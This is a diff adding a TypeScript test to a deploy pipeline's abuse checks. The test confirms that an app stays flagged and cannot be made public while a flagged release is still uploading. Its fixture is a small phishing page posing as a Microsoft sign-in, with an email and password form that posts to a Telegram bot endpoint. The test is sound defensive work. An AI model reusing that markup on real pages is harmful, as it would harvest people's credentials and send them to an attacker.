@@ -314,3 +314,38 @@ describe("an upload that doesn't finish", () => {
     expect(bucket.objects.size).toBe(0);
   });
 });
+
+describe("a flagged release still uploading when a clean one goes live (Council rounds 3 and 4)", () => {
+  test("keeps the app flagged, so it can't be widened before the flagged release is done", async () => {
+    const owner = await store.users.upsert("flag-race@acme.com");
+    await store.abuse.approvePublicSharing(owner.id, "ops@easier.test", "test");
+    const { app } = await store.apps.createOrGet(owner, "flag-race");
+    const bucket = pausingBucket();
+    const pipeline = createDeployPipeline(store, new IapSseHub(store.db), undefined, undefined, {
+      client: bucket.client,
+      name: "test-bucket",
+    });
+    const kit = `<title>Sign in to your Microsoft account</title>
+      <form action="https://api.telegram.org/bot1:x/sendMessage"><input type="email"><input type="password"></form>`;
+    // The flagged release is checked (the app is private: it may go on, flagged) and its upload is in flight.
+    const flagged = pipeline.publish(app, owner, "human", { "index.html": text(kit) });
+    expect(await within(bucket.uploading, 2_000)).toBe("done");
+    expect((await store.apps.getById(app.id))?.content_flagged_at).toBeGreaterThan(0);
+
+    // A clean release goes live meanwhile: the flag stays, and widening is refused.
+    await pipeline.publish((await store.apps.getById(app.id))!, owner, "human", { "index.html": text("<h1>clean</h1>") });
+    expect((await store.apps.getById(app.id))?.content_flagged_at).toBeGreaterThan(0);
+    const widen = await store.apps.updateSharing(app.id, owner, { visibility: "public" }).then(
+      () => null,
+      (e: { code?: string }) => e.code,
+    );
+    expect(widen).toBe("content_flagged");
+
+    // The flagged release goes live on the still-private app, flagged.
+    bucket.release();
+    await flagged;
+    const live = await store.apps.getById(app.id);
+    expect(live?.visibility).toBe("restricted");
+    expect(live?.content_flagged_at).toBeGreaterThan(0);
+  });
+});
